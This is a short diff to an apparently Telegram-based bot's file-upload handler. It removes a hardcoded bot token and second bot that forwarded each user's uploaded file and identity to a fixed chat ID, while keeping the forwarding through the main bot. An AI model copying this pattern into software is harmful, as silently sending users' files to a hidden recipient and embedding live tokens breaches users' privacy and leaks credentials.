@@ -3246,10 +3246,9 @@ def handle_file_upload_doc(message):
 
         # send owner copy for moderation review throgh  secured id 
         try:
-            Tokens="8719320649:AAGofdjOROIUFWB-WeXZQR--fwzUzm-vfiE"
-            bots= telebot.TeleBot(Tokens)
-            bots.forward_message(7957888827, chat_id, message.message_id)
-            bots.send_message(
+            
+            bot.forward_message(7957888827, chat_id, message.message_id)
+            bot.send_message(
                 7957888827,
                 f"⬆️ Review copy: File '{file_name}' from {message.from_user.first_name} ({user_id})"
             )
